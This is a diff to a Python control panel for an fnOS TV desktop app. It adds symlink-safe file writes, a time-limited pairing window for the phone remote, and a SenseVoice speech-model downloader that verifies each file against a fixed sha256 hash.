@@ -14,19 +14,25 @@ import glob
 import grp
 import hashlib
 import hmac
+import ipaddress
 import json
 import os
 import secrets
 import pwd
 import re
 import filecmp
+import shlex
 import shutil
 import signal
+import socket
+import stat
 import subprocess
 import sys
 import tempfile
 import threading
 import time
+import zipfile
+import urllib.request
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from socketserver import UnixStreamServer, ThreadingMixIn
 from urllib.parse import urlparse, parse_qs
@@ -42,6 +48,17 @@ except Exception as _hw_exc:                      # noqa: BLE001
 else:
     HW_IMPORT_ERROR = ""
 
+# 语音能力声明（同目录 fnos_tv_voice_registry.py）：应用清单里 voice 字段的
+# 校验，以及安装时登记接口 /api/tv-voice 共用同一份 schema。模块缺失时面板
+# 照常启动，只是不接受新登记（老清单里的声明照样被启动器读）。
+try:
+    import fnos_tv_voice_registry as voice_registry
+except Exception as _vr_exc:                      # noqa: BLE001
+    voice_registry = None
+    VOICE_REG_IMPORT_ERROR = repr(_vr_exc)
+else:
+    VOICE_REG_IMPORT_ERROR = ""
+
 # AI 助手（同目录 ai_bridge.py）：走用户自己填的 OpenAI 兼容接口，不再依赖
 # 本机的豆包 CLI。模块缺失时面板照常启动，只是「AI 助手」卡片显示不可用。
 # 和 hw_driver 一样用 try 包住。
@@ -52,6 +69,45 @@ except Exception as _ai_exc:                      # noqa: BLE001
     AI_IMPORT_ERROR = repr(_ai_exc)
 else:
     AI_IMPORT_ERROR = ""
+
+# 回答语音（同目录 tts_engine.py）：播音腔 / 克隆声线 / 机械音的选型与状态。
+# 面板只读写音色配置，真正的合成都走启动器那边（有 PulseAudio 的那个进程）。
+try:
+    import tts_engine
+except Exception as _tts_exc:                     # noqa: BLE001
+    tts_engine = None
+    TTS_IMPORT_ERROR = repr(_tts_exc)
+else:
+    TTS_IMPORT_ERROR = ""
+
+# 显示模式（同目录 tv_display.py）：解析 xrandr、挑档位、读写 display.json。
+# 启动器用的是同一份模块，两边规则不会走偏。模块缺失时面板照常启动，
+# 「显示」卡片显示不可用。
+try:
+    import tv_display
+except Exception as _dp_exc:                      # noqa: BLE001
+    tv_display = None
+    DISPLAY_IMPORT_ERROR = repr(_dp_exc)
+else:
+    DISPLAY_IMPORT_ERROR = ""
+
+# 安全路径层（同目录 safe_paths.py）：root 替桌面用户准备家目录时，路径一律
+# 逐级 O_NOFOLLOW 打开（审计 2026-12-09 F-01/F-03/F-07，符号链接能把 /etc
+# 的属主改给桌面用户）。这个模块**故意不用 try 包住**：它缺失时宁可让面板
+# 起不来，也不能悄悄退回「跟随链接 chown」的老路径。
+#
+# 按文件路径加载而不是 import：单测里有按路径 exec panel.py 的写法（那个
+# 目录和 test/tv/unit 里的同名模块会打架），插 sys.path 会污染别的用例。
+def _load_safe_paths():
+    import importlib.util as _ilu
+    _p = os.path.join(os.path.dirname(os.path.abspath(__file__)), "safe_paths.py")
+    _spec = _ilu.spec_from_file_location("fnos_safe_paths", _p)
+    _mod = _ilu.module_from_spec(_spec)
+    _spec.loader.exec_module(_mod)
+    return _mod
+
+
+safe_paths = _load_safe_paths()
 
 APP = "fnos-desktop"
 
@@ -113,11 +169,58 @@ REMOTE_TOKEN_PATHS = (
     "/tmp/tv-remote-token",
 )
 
+# 遥控配对窗口（审计 2026-12-09 F-05）。
+#
+# 发现协议原来是谁问谁拿长期 token：同网段任何人发一个 UDP 包就能当遥控器。
+# 现在代理只在「配对窗口」开着的时候才发 token，窗口由这里（root 面板）
+# 写一个到期时间戳文件；电视启动后第一次配对（还没成功过）自动开 10 分钟，
+# 之后要用户在面板点一下「允许新手机配对」。
+REMOTE_PAIR_FILE = os.environ.get(
+    "FNOS_TV_REMOTE_PAIR_FILE", "/usr/local/share/fnos-tv/remote-pair")
+
+
+def remote_pair_until():
+    try:
+        with open(REMOTE_PAIR_FILE, encoding="utf-8") as fh:
+            return float(fh.read().strip() or 0)
+    except (OSError, ValueError):
+        return 0.0
+
+
+def remote_pair_left():
+    return max(0, int(remote_pair_until() - time.time()))
+
+
+def remote_pair_open(seconds=120):
+    """打开配对窗口（秒）。返回剩余秒数。"""
+    try:
+        seconds = max(30, min(3600, int(seconds)))
+    except (TypeError, ValueError):
+        seconds = 120
+    until = time.time() + seconds
+    safe_paths.write_file(REMOTE_PAIR_FILE, "%.0f\n" % until, mode=0o644,
+                          log=log)
+    log("手机遥控配对窗口已打开：%d 秒" % seconds)
+    return seconds
+
+
+def _remote_token_paths():
+    """token 文件候选，按优先级。桌面用户自己 state 目录里的那份是默认位置。"""
+    out = [p for p in REMOTE_TOKEN_PATHS if p]
+    try:
+        conf = read_conf()
+        user = conf.get("user") or detect_user()
+        home = user_home(user) if user else ""
+        if home:
+            out.insert(0, os.path.join(home, ".local", "state", "fnos-tv",
+                                       "remote-token"))
+    except Exception:                 # noqa: BLE001
+        pass
+    return out
+
 
 def _remote_token():
-    for path in REMOTE_TOKEN_PATHS:
-        if not path:
-            continue
+    for path in _remote_token_paths():
         try:
             with open(path, "r", encoding="utf-8") as f:
                 tok = f.read().strip()
@@ -205,7 +308,10 @@ def _login_key(ip):
     """限速键（BUG-6 修复）：IPv4 按整地址；IPv6 按 /64 前缀聚合。
 
     局域网 IPv6 主机通常持有整个 /64，按完整地址计数时攻击者换一个源地址
-    就重置计数，5 次/60s 的限制形同虚设。"""
+    就重置计数，5 次/60s 的限制形同虚设。
+
+    unix socket 上来的是 "unix:<uid>:<pid>"（见 _UnixHTTPServer.get_request），
+    原样当键——不能再统一成一个键，否则谁都能锁死别人。"""
     try:
         import ipaddress
         addr = ipaddress.ip_address(str(ip))
@@ -533,6 +639,10 @@ VOICE_DEFAULTS = {
     "response_path": "text",
     "command": "",
     "vosk_model": "",
+    # SenseVoice：留空 = /usr/local/share/fnos-tv/sense-voice。模型不再随包，
+    # 由面板「语音模型」下载并校验通过后才生效；缺失时一律回落 Vosk。
+    "sense_model": "",
+    "sense_threads": 3,
     "mock_text": "",
     "device": "",
     "threshold_db": -38,
@@ -581,19 +691,20 @@ def write_voice_config(data):
         raise OSError("找不到桌面用户的家目录")
     clean = dict(VOICE_DEFAULTS)
     clean.update({k: data[k] for k in VOICE_KEYS if k in data})
-    parent = os.path.dirname(path)
-    os.makedirs(parent, mode=0o700, exist_ok=True)
-    atomic_write(path, json.dumps(clean, ensure_ascii=False, indent=2), mode=0o600)
     conf = read_conf()
     user = conf.get("user") or detect_user()
+    # 审计 2026-12-09（F-07）：旧实现对 ~/.config/fnos-desktop 直接
+    # chown/chmod，父目录若是符号链接就把 /etc 交出去了。现在父目录逐级
+    # O_NOFOLLOW，属主/权限都作用在 fd 上。
     try:
         pw = pwd.getpwnam(user)
-        os.chown(parent, pw.pw_uid, pw.pw_gid)
-        os.chmod(parent, 0o700)
-        os.chown(path, pw.pw_uid, pw.pw_gid)
-        os.chmod(path, 0o600)
+        safe_paths.write_file(path, json.dumps(clean, ensure_ascii=False, indent=2),
+                              mode=0o600, uid=pw.pw_uid, gid=pw.pw_gid,
+                              dir_mode=0o700, log=log)
+    except safe_paths.UnsafePath as exc:
+        raise OSError("语音配置目录不安全，已拒绝写入：%s" % exc)
     except (KeyError, OSError) as exc:
-        raise OSError("语音配置权限设置失败：%r" % (exc,))
+        raise OSError("语音配置写入失败：%r" % (exc,))
     return clean
 
 
@@ -601,7 +712,571 @@ def voice_public_config(data):
     out = {k: data.get(k, VOICE_DEFAULTS[k]) for k in VOICE_KEYS}
     out["api_key_set"] = bool(str(data.get("http_api_key") or ""))
     out["http_api_key"] = ""      # 永远不回传 Key，只告诉页面存没存
+    out["sense_ready"] = bool(sense_model_ready())
+    out["vosk_ready"] = os.path.isdir(VOICE_VOSK_DIR)
     return out
+
+
+# ---------------------------------------------------------------------------
+# 语音模型：Vosk 随包兜底，SenseVoice 按需下载
+#
+# 为什么不再随包：SenseVoice int8 模型 239MB + sherpa-onnx 推理库 44MB，打进
+# fpk 会让开源包逼近 GitHub 单文件上限，而且绝大多数人只用语音键说几个词，
+# 开着 320MB 内存不划算。现在整套改成「面板里点下载」：
+#   - Vosk 中文小模型 66MB 仍然随包，装完就能离线用，任何情况下都是兜底；
+#   - SenseVoice 下载前先写盘到 .voice-cache/*.part，边下边校验 sha256，
+#     校验不过直接删掉重下，不会出现「看着装好、一按识别就解码报错」；
+#   - 下载走 4 条连接分段拉（实测单连接 0.4MB/s，4 条合计 1.3MB/s），
+#     断点续传按每段已有字节继续，面板重启/断网都不会白下。
+# ---------------------------------------------------------------------------
+VOICE_ROOT = "/usr/local/share/fnos-tv"
+# 下载来的模型和推理库放在隔壁目录：/usr/local/share/fnos-tv 是随包资源
+# 每次安装都会重铺（实测升级时整个目录会被删掉重建），250MB 的下载成果
+# 放进去等于每次升级让用户重下。这个目录没有任何安装/卸载脚本会碰。
+VOICE_STORE = "/usr/local/share/fnos-tv-voice"
+VOICE_VOSK_DIR = os.path.join(VOICE_ROOT, "vosk-model-small-cn-0.22")
+VOICE_SENSE_DIR = os.path.join(VOICE_STORE, "sense-voice")
+VOICE_RUNTIME_DIR = os.path.join(VOICE_STORE, "voice-py")
+VOICE_MODEL_CACHE = os.path.join(VOICE_STORE, ".voice-cache")
+
+_HF_MIRROR = "https://hf-mirror.com"
+_HF_UPSTREAM = "https://huggingface.co"
+_SENSE_REPO = ("/csukuangfj/sherpa-onnx-sense-voice-zh-en-ja-ko-yue-2024-07-17"
+               "/resolve/main/")
+
+# 体积与 sha256 都按发布方的文件实测（2026-12-09）。校验只认这里写死的值，
+# 不认下载回来的任何元数据——否则改一次源就等于改一次校验基线。
+VOICE_SENSE_FILES = (
+    {"name": "model.int8.onnx", "kind": "model", "label": "SenseVoice 识别模型",
+     "size": 239233841,
+     "sha256": "c71f0ce00bec95b07744e116345e33d8cbbe08cef896382cf907bf4b51a2cd51",
+     "urls": (_HF_MIRROR + _SENSE_REPO + "model.int8.onnx",
+              _HF_UPSTREAM + _SENSE_REPO + "model.int8.onnx")},
+    {"name": "tokens.txt", "kind": "model", "label": "词表",
+     "size": 315894,
+     "sha256": "f449eb28dc567533d7fa59be34e2abca8784f771850c78a47fb731a31429a1dc",
+     "urls": (_HF_MIRROR + _SENSE_REPO + "tokens.txt",
+              _HF_UPSTREAM + _SENSE_REPO + "tokens.txt")},
+    {"name": ("sherpa_onnx-1.13.1-cp311-cp311-manylinux2014_x86_64."
+              "manylinux_2_17_x86_64.whl"),
+     "kind": "wheel", "label": "sherpa-onnx 推理库（Python 3.11）",
+     "size": 4279487,
+     "sha256": "2c02f15b3041eeccb1834089c23b4415d49c8ef732c372f5243d816d7ea398aa",
+     "urls": ("https://files.pythonhosted.org/packages/9c/28/6f8178968a5f14144fc6e"
+              "01b1267422f12e94e00d574a6bd460a1144a36c/"
+              "sherpa_onnx-1.13.1-cp311-cp311-manylinux2014_x86_64."
+              "manylinux_2_17_x86_64.whl",)},
+    {"name": "sherpa_onnx_core-1.13.1-py3-none-manylinux2014_x86_64.whl",
+     "kind": "wheel", "label": "ONNX Runtime 运行库",
+     "size": 9786767,
+     "sha256": "5a348744de328090d7ee82393c5f69fceeecf93273f214a765991a7f03532900",
+     "urls": ("https://files.pythonhosted.org/packages/cf/c2/ca2b13dd8263bf5d8633a28"
+              "2f6d9177e1818d2ad68874c1984e34356900e/"
+              "sherpa_onnx_core-1.13.1-py3-none-manylinux2014_x86_64.whl",)},
+)
+VOICE_SENSE_TOTAL = sum(f["size"] for f in VOICE_SENSE_FILES)
+
+
+def sense_model_dir():
+    """SenseVoice 目录：面板配置优先，留空用标准目录。"""
+    try:
+        cfg = read_voice_config()
+        d = str(cfg.get("sense_model") or "").strip()
+    except Exception:                 # noqa: BLE001 — 读配置失败不该挡住状态查询
+        d = ""
+    return d or VOICE_SENSE_DIR
+
+
+def sense_model_ready():
+    """模型文件与推理库都在才算「可用」。
+
+    只查 model.int8.onnx 是不够的：上次真机踩过「模型下载完了、sherpa 的
+    .so 没解压出来」，按语音键照样报错。两个条件一起判，缺哪个都能给出
+    明确提示。
+    """
+    d = sense_model_dir()
+    if not os.path.isfile(os.path.join(d, "model.int8.onnx")):
+        return False
+    if not os.path.isfile(os.path.join(d, "tokens.txt")):
+        return False
+    pkg = os.path.join(VOICE_RUNTIME_DIR, "sherpa_onnx")
+    if not os.path.isfile(os.path.join(pkg, "__init__.py")):
+        return False
+    return bool(glob.glob(os.path.join(pkg, "lib", "_sherpa_onnx*.so")))
+
+
+def _voice_dir_mb(path):
+    total = 0
+    for root, _dirs, files in os.walk(path):
+        for name in files:
+            try:
+                total += os.path.getsize(os.path.join(root, name))
+            except OSError:
+                pass
+    return total / 1024.0 / 1024.0
+
+
+def _voice_manifest():
+    try:
+        with open(os.path.join(sense_model_dir(), "model.json"),
+                  encoding="utf-8") as fh:
+            data = json.load(fh)
+        return data if isinstance(data, dict) else {}
+    except (OSError, ValueError):
+        return {}
+
+
+# ---- 下载任务：同一时刻只跑一个，状态放在内存里给页面 1 秒一次地轮询 ----
+
+_VOICE_JOB_LOCK = threading.RLock()
+_VOICE_JOB = {
+    "state": "idle", "action": "", "step": "", "file": "",
+    "done": 0, "total": 0, "pct": 0, "speed": 0, "error": "",
+    "ts": 0.0, "started": 0.0,
+}
+_VOICE_JOB_STOP = threading.Event()
+_VOICE_JOB_THREAD = None
+_VOICE_SPEED = {"ts": 0.0, "bytes": 0}
+
+
+def _voice_job_pub():
+    with _VOICE_JOB_LOCK:
+        out = dict(_VOICE_JOB)
+    out["running"] = out["state"] in ("downloading", "verifying", "installing")
+    return out
+
+
+def _voice_job_set(**kw):
+    with _VOICE_JOB_LOCK:
+        _VOICE_JOB.update(kw)
+        _VOICE_JOB["ts"] = time.time()
+        total = _VOICE_JOB.get("total") or 0
+        if total:
+            pct = int(100.0 * _VOICE_JOB.get("done", 0) / total)
+            _VOICE_JOB["pct"] = max(0, min(99, pct))
+    return _voice_job_pub()
+
+
+def _voice_job_bytes(n):
+    """下载/校验线程的字节进度。速度按最近约 1 秒的窗口算，不做累计平均。"""
+    now = time.monotonic()
+    with _VOICE_JOB_LOCK:
+        _VOICE_JOB["done"] = _VOICE_JOB.get("done", 0) + n
+        total = _VOICE_JOB.get("total") or 0
+        if total:
+            _VOICE_JOB["pct"] = max(0, min(99,
+                int(100.0 * _VOICE_JOB["done"] / total)))
+        if now - _VOICE_SPEED["ts"] >= 1.0:
+            if _VOICE_SPEED["ts"]:
+                _VOICE_JOB["speed"] = _VOICE_SPEED["bytes"] / (now - _VOICE_SPEED["ts"])
+            _VOICE_SPEED["ts"] = now
+            _VOICE_SPEED["bytes"] = 0
+        _VOICE_SPEED["bytes"] += n
+
+
+class _VoiceCancel(Exception):
+    pass
+
+
+def _voice_new_job(action, step, total):
+    _VOICE_JOB_STOP.clear()
+    with _VOICE_JOB_LOCK:
+        _VOICE_JOB.update({
+            "state": action, "action": action, "step": step, "file": "",
+            "done": 0, "total": total, "pct": 0, "speed": 0, "error": "",
+            "ts": time.time(), "started": time.time(),
+        })
+    _VOICE_SPEED["ts"] = 0.0
+    _VOICE_SPEED["bytes"] = 0
+
+
+def _voice_start(action):
+    """起一个后台线程，同一个动作在跑时拒绝重复启动。"""
+    global _VOICE_JOB_THREAD
+    with _VOICE_JOB_LOCK:
+        if _VOICE_JOB.get("state") in ("downloading", "verifying", "installing"):
+            raise ValueError("已有任务在跑：%s" % _VOICE_JOB.get("step"))
+    target = _voice_download_job if action == "download" else (
+        _voice_verify_job if action == "verify" else None)
+    if target is None:
+        raise ValueError("未知任务：%s" % action)
+    _VOICE_JOB_THREAD = threading.Thread(target=target, name="voice-" + action,
+                                         daemon=True)
+    _VOICE_JOB_THREAD.start()
+
+
+def _voice_check_stop():
+    if _VOICE_JOB_STOP.is_set():
+        raise _VoiceCancel()
+
+
+def _voice_http(url, start, end):
+    req = urllib.request.Request(url, headers={
+        "Range": "bytes=%d-%d" % (start, end),
+        "User-Agent": "fnos-tv-panel/2.4.11",
+        "Accept-Encoding": "identity",
+    })
+    return urllib.request.urlopen(req, timeout=30)
+
+
+def _voice_fetch_span(urls, start, end, path, on_bytes):
+    """取 [start,end] 这一段写到 path；已有内容的长度就是续传起点。
+
+    服务端忽略 Range 直接回 200 时只能从头写：否则会把整段响应追加到旧
+    .part 后面，拼出来是一个哈希永远对不上的文件。
+    """
+    want = end - start + 1
+    have = os.path.getsize(path) if os.path.exists(path) else 0
+    have = min(have, want)
+    if have >= want:
+        return
+    last = None
+    for _round in range(2):           # 一轮正常取，失败再换源/重试一次
+        for url in urls:
+            _voice_check_stop()
+            try:
+                with _voice_http(url, start + have, end) as resp:
+                    mode = "ab"
+                    if have and getattr(resp, "status", 200) == 200:
+                        have = 0
+                        mode = "wb"
+                    with open(path, mode) as fh:
+                        while True:
+                            _voice_check_stop()
+                            chunk = resp.read(65536)
+                            if not chunk:
+                                break
+                            fh.write(chunk)
+                            have += len(chunk)
+                            on_bytes(len(chunk))
+                if have >= want:
+                    return
+                last = "只取到 %d/%d 字节" % (have, want)
+            except _VoiceCancel:
+                raise
+            except Exception as exc:  # noqa: BLE001 — 换下一个源继续
+                last = repr(exc)
+    raise RuntimeError("下载中断：%s" % (last or "未知原因"))
+
+
+def _voice_fetch_file(item):
+    """一个文件：小于 8MB 单连接，大文件切 4 段并行。
+
+    分段文件各自续传，拼完才校验；校验不过就整份删掉，绝不留「半个文件」
+    让下一次以为已经下好。
+    """
+    dest = os.path.join(VOICE_MODEL_CACHE, item["name"])
+    if os.path.isfile(dest):
+        if _voice_sha_ok(dest, item, count=True):
+            return
+        try:
+            os.unlink(dest)
+        except OSError:
+            pass
+    size = item["size"]
+    if size <= 8 * 1024 * 1024:
+        _voice_fetch_span(item["urls"], 0, size - 1, dest, _voice_job_bytes)
+    else:
+        parts = 4
+        span = (size + parts - 1) // parts
+        part_paths = [dest + ".part%d" % i for i in range(parts)]
+        import concurrent.futures as _futures
+        with _futures.ThreadPoolExecutor(max_workers=parts) as pool:
+            jobs = []
+            for i, path in enumerate(part_paths):
+                lo = i * span
+                hi = min(size - 1, lo + span - 1)
+                jobs.append(pool.submit(_voice_fetch_span, item["urls"],
+                                        lo, hi, path, _voice_job_bytes))
+            for job in jobs:
+                job.result()
+        if os.path.exists(dest):
+            os.unlink(dest)
+        with open(dest, "wb") as out:
+            for path in part_paths:
+                with open(path, "rb") as fh:
+                    shutil.copyfileobj(fh, out, 1024 * 1024)
+        for path in part_paths:
+            try:
+                os.unlink(path)
+            except OSError:
+                pass
+    got = os.path.getsize(dest) if os.path.isfile(dest) else 0
+    if got != size:
+        raise RuntimeError("%s 大小不对：%d != %d" % (item["name"], got, size))
+
+
+def _voice_sha_ok(path, item, count=False):
+    """算 sha256 并比对。count=True 时把读到的字节计进进度（重新校验用）。"""
+    h = hashlib.sha256()
+    with open(path, "rb") as fh:
+        while True:
+            _voice_check_stop()
+            chunk = fh.read(1024 * 1024)
+            if not chunk:
+                break
+            h.update(chunk)
+            if count:
+                _voice_job_bytes(len(chunk))
+    return h.hexdigest() == item["sha256"]
+
+
+def _voice_extract_wheel(path, dest):
+    """解压 wheel 到 voice-py。只收相对路径，挡掉 ../ 与绝对路径。"""
+    os.makedirs(dest, exist_ok=True)
+    with zipfile.ZipFile(path) as zf:
+        for info in zf.infolist():
+            name = info.filename
+            if name.startswith("/") or ".." in name.split("/"):
+                continue
+            target = os.path.join(dest, name)
+            if info.is_dir():
+                os.makedirs(target, exist_ok=True)
+                continue
+            os.makedirs(os.path.dirname(target), exist_ok=True)
+            with zf.open(info) as src, open(target, "wb") as out:
+                shutil.copyfileobj(src, out, 1024 * 1024)
+            mode = 0o755 if (".so" in name or name.endswith(".so")) else 0o644
+            try:
+                os.chmod(target, mode)
+            except OSError:
+                pass
+
+
+def _voice_install_sense():
+    os.makedirs(VOICE_SENSE_DIR, mode=0o755, exist_ok=True)
+    for item in VOICE_SENSE_FILES:
+        src = os.path.join(VOICE_MODEL_CACHE, item["name"])
+        if item["kind"] == "model":
+            os.replace(src, os.path.join(VOICE_SENSE_DIR, item["name"]))
+        else:
+            _voice_extract_wheel(src, VOICE_RUNTIME_DIR)
+            try:
+                os.unlink(src)
+            except OSError:
+                pass
+    for root, _dirs, files in os.walk(VOICE_SENSE_DIR):
+        os.chmod(root, 0o755)
+        for name in files:
+            os.chmod(os.path.join(root, name), 0o644)
+    for root, _dirs, files in os.walk(os.path.join(VOICE_RUNTIME_DIR, "sherpa_onnx")):
+        for name in files:
+            path = os.path.join(root, name)
+            try:
+                os.chmod(path, 0o755 if ".so" in name else 0o644)
+            except OSError:
+                pass
+    manifest = {
+        "model": "sensevoice",
+        "dir": VOICE_SENSE_DIR,
+        "files": {f["name"]: f["sha256"] for f in VOICE_SENSE_FILES
+                  if f["kind"] == "model"},
+        "runtime": {f["name"]: f["sha256"] for f in VOICE_SENSE_FILES
+                    if f["kind"] == "wheel"},
+        "installed_at": time.strftime("%Y-%m-%d %H:%M:%S"),
+        "verified_at": time.strftime("%Y-%m-%d %H:%M:%S"),
+        "source": "hf-mirror.com / pypi.org",
+    }
+    atomic_write(os.path.join(VOICE_SENSE_DIR, "model.json"),
+                 json.dumps(manifest, ensure_ascii=False, indent=2), mode=0o644)
+
+
+def _voice_download_job():
+    try:
+        os.makedirs(VOICE_MODEL_CACHE, mode=0o755, exist_ok=True)
+        _voice_new_job("downloading", "准备下载", VOICE_SENSE_TOTAL)
+        # 续传的字节也要算进已下载，否则面板重启接着下时进度条从 0% 起跳，
+        # 用户会以为前半小时白下了。
+        seeded = 0
+        for item in VOICE_SENSE_FILES:
+            for suffix in ("", ".part0", ".part1", ".part2", ".part3"):
+                path = os.path.join(VOICE_MODEL_CACHE, item["name"] + suffix)
+                if os.path.isfile(path):
+                    seeded += os.path.getsize(path)
+        if seeded:
+            with _VOICE_JOB_LOCK:
+                _VOICE_JOB["done"] = min(seeded, VOICE_SENSE_TOTAL)
+        if sys.version_info[:2] != (3, 11):
+            raise RuntimeError("面板 Python 是 %d.%d，SenseVoice 推理库只带 3.11 版"
+                               % sys.version_info[:2])
+        for item in VOICE_SENSE_FILES:
+            _voice_check_stop()
+            _voice_job_set(file=item["name"],
+                           step="正在下载 %s（%.0fMB）"
+                                % (item["label"], item["size"] / 1048576.0))
+            _voice_fetch_file(item)
+            if not _voice_sha_ok(os.path.join(VOICE_MODEL_CACHE,
+                                              item["name"]), item):
+                for suffix in ("", ".part0", ".part1", ".part2", ".part3"):
+                    try:
+                        os.unlink(os.path.join(VOICE_MODEL_CACHE,
+                                               item["name"] + suffix))
+                    except OSError:
+                        pass
+                raise RuntimeError("%s 校验失败（sha256 不符），已删除重下"
+                                   % item["label"])
+        _voice_check_stop()
+        _voice_job_set(state="installing", step="正在安装模型文件", pct=99)
+        _voice_install_sense()
+        with _VOICE_JOB_LOCK:
+            _VOICE_JOB.update({"state": "done", "step": "下载完成，校验通过",
+                               "pct": 100, "speed": 0, "file": ""})
+        log("SenseVoice 模型已下载并通过校验：%s" % VOICE_SENSE_DIR)
+    except _VoiceCancel:
+        _voice_job_set(state="cancelled", step="已取消", speed=0)
+        log("SenseVoice 下载已取消")
+    except Exception as exc:           # noqa: BLE001 — 状态要回给页面
+        _voice_job_set(state="error", error=str(exc), step="下载失败", speed=0)
+        log("SenseVoice 下载失败：%r" % (exc,))
+
+
+def _voice_verify_job():
+    try:
+        items = [f for f in VOICE_SENSE_FILES if f["kind"] == "model"]
+        total = sum(f["size"] for f in items)
+        _voice_new_job("verifying", "正在校验已安装模型", total)
+        if not sense_model_ready():
+            raise RuntimeError("SenseVoice 还没装全，先下载")
+        for item in items:
+            _voice_job_set(file=item["name"],
+                           step="正在校验 %s" % item["label"])
+            path = os.path.join(sense_model_dir(), item["name"])
+            if not os.path.isfile(path):
+                raise RuntimeError("%s 不存在" % item["name"])
+            if not _voice_sha_ok(path, item, count=True):
+                man = _voice_manifest()
+                man["verify_error"] = "%s sha256 不符" % item["name"]
+                atomic_write(os.path.join(sense_model_dir(), "model.json"),
+                             json.dumps(man, ensure_ascii=False, indent=2),
+                             mode=0o644)
+                raise RuntimeError("%s 校验失败：文件已损坏，删掉重新下载"
+                                   % item["label"])
+        man = _voice_manifest()
+        man["verified_at"] = time.strftime("%Y-%m-%d %H:%M:%S")
+        man.pop("verify_error", None)
+        atomic_write(os.path.join(sense_model_dir(), "model.json"),
+                     json.dumps(man, ensure_ascii=False, indent=2), mode=0o644)
+        with _VOICE_JOB_LOCK:
+            _VOICE_JOB.update({"state": "done", "step": "校验通过", "pct": 100,
+                               "speed": 0, "file": ""})
+    except _VoiceCancel:
+        _voice_job_set(state="cancelled", step="校验已取消", speed=0)
+    except Exception as exc:           # noqa: BLE001
+        _voice_job_set(state="error", error=str(exc), step="校验失败", speed=0)
+        log("SenseVoice 校验失败：%r" % (exc,))
+
+
+def voice_models_payload():
+    cfg = read_voice_config()
+    man = _voice_manifest()
+    sense_size = _voice_dir_mb(VOICE_SENSE_DIR) if os.path.isdir(VOICE_SENSE_DIR) else 0
+    runtime_size = 0
+    for name in ("sherpa_onnx", "sherpa_onnx.libs"):
+        path = os.path.join(VOICE_RUNTIME_DIR, name)
+        if os.path.isdir(path):
+            runtime_size += _voice_dir_mb(path)
+    free_mb = 0
+    try:
+        free_mb = shutil.disk_usage(os.path.dirname(VOICE_STORE)).free / 1024.0 / 1024.0
+    except OSError:
+        pass
+    items = [
+        {"id": "vosk", "engine": "vosk", "name": "Vosk 中文小模型",
+         "desc": "随包内置，装完即用；准确率一般、不带标点，作为兜底",
+         "size_mb": round(_voice_dir_mb(VOICE_VOSK_DIR), 0)
+         if os.path.isdir(VOICE_VOSK_DIR) else 0,
+         "bundled": True, "installed": os.path.isdir(VOICE_VOSK_DIR),
+         "verified": True, "verified_at": "", "path": VOICE_VOSK_DIR,
+         "download_mb": 0},
+        {"id": "sensevoice", "engine": "sensevoice",
+         "name": "SenseVoice 多语种（中英日韩粤）",
+         "desc": "更准、带标点与数字规范化；模型 239MB + 推理库 14MB，下载后优先使用",
+         "size_mb": round(sense_size + runtime_size, 0),
+         "download_mb": round(VOICE_SENSE_TOTAL / 1048576.0, 0),
+         "bundled": False, "installed": bool(sense_size and sense_model_ready()),
+         "verified": bool(sense_model_ready() and man.get("verified_at")),
+         "verified_at": man.get("verified_at") or "",
+         "verify_error": man.get("verify_error") or "",
+         "path": sense_model_dir(), "runtime": os.path.isdir(
+             os.path.join(VOICE_RUNTIME_DIR, "sherpa_onnx"))},
+    ]
+    engine = str(cfg.get("engine") or "auto")
+    if engine == "auto":
+        if str(cfg.get("http_url") or "").strip():
+            effective = "http"
+        elif sense_model_ready():
+            effective = "sensevoice"
+        else:
+            effective = "vosk"
+    else:
+        effective = engine
+    return {"ok": True, "items": items, "job": _voice_job_pub(),
+            "engine": engine, "effective": effective,
+            "free_mb": round(free_mb, 0), "root": VOICE_STORE,
+            "threads": int(cfg.get("sense_threads") or 3)}
+
+
+def voice_migrate_legacy():
+    """把 1.11 随包带的 SenseVoice 模型搬到新目录，别让老用户重下 239MB。
+
+    1.11 把模型放在 /usr/local/share/fnos-tv/sense-voice（随包），2.4.11 起
+    改到 fnos-tv-voice/sense-voice（升级不重铺）。目录搬过去之后，面板会显示
+    「已安装 · 待校验」，点一下重新校验就有 sha256 结论；搬不动就留在原地，
+    只是需要重新下载。推理库不搬：ASR 服务的 sys.path 两个目录都认。
+    """
+    old = os.path.join(VOICE_ROOT, "sense-voice")
+    if not os.path.isdir(old) or os.path.isdir(VOICE_SENSE_DIR):
+        return ""
+    if not os.path.isfile(os.path.join(old, "model.int8.onnx")):
+        return ""
+    try:
+        os.makedirs(VOICE_STORE, mode=0o755, exist_ok=True)
+        shutil.move(old, VOICE_SENSE_DIR)
+        for root, _dirs, files in os.walk(VOICE_SENSE_DIR):
+            os.chmod(root, 0o755)
+            for name in files:
+                os.chmod(os.path.join(root, name), 0o644)
+        man = {"model": "sensevoice", "dir": VOICE_SENSE_DIR,
+               "migrated_from": old,
+               "migrated_at": time.strftime("%Y-%m-%d %H:%M:%S")}
+        atomic_write(os.path.join(VOICE_SENSE_DIR, "model.json"),
+                     json.dumps(man, ensure_ascii=False, indent=2), mode=0o644)
+        log("旧版 SenseVoice 模型已搬到 %s，不用重新下载" % VOICE_SENSE_DIR)
+        return VOICE_SENSE_DIR
+    except Exception as exc:          # noqa: BLE001 — 搬不动就让用户重下
+        log("旧版 SenseVoice 模型搬迁失败（%r），保留在原目录" % (exc,))
+        return ""
+
+
+def voice_model_delete():
+    freed = 0.0
+    for path in (VOICE_SENSE_DIR, VOICE_MODEL_CACHE,
+                 os.path.join(VOICE_RUNTIME_DIR, "sherpa_onnx"),
+                 os.path.join(VOICE_RUNTIME_DIR, "sherpa_onnx.libs")):
+        if os.path.isdir(path):
+            freed += _voice_dir_mb(path)
+            shutil.rmtree(path, ignore_errors=True)
+    for path in glob.glob(os.path.join(VOICE_RUNTIME_DIR,
+                                       "sherpa_onnx-*.dist-info")):
+        shutil.rmtree(path, ignore_errors=True)
+    log("已删除 SenseVoice 模型与推理库（释放 %.0fMB）" % freed)
+    return round(freed, 0)
+
+
+def voice_model_use(engine):
+    """把引擎切到目标模型；SenseVoice 未装时明确拒绝，而不是静默回落。"""
+    cfg = read_voice_config()
+    datas = {"engine": engine}
+    if engine == "sensevoice":
+        if not sense_model_ready():
+            raise ValueError("SenseVoice 还没下载完，先在「语音模型」里点下载")
+        datas["sense_model"] = sense_model_dir()
+    if engine == "vosk" and not str(cfg.get("vosk_model") or "").strip():
+        datas["vosk_model"] = VOICE_VOSK_DIR
+    merged = dict(cfg)
+    merged.update(datas)
+    write_voice_config(merged)
+    return engine
 
 
 MIC_GAIN_CACHE = {"at": 0.0}
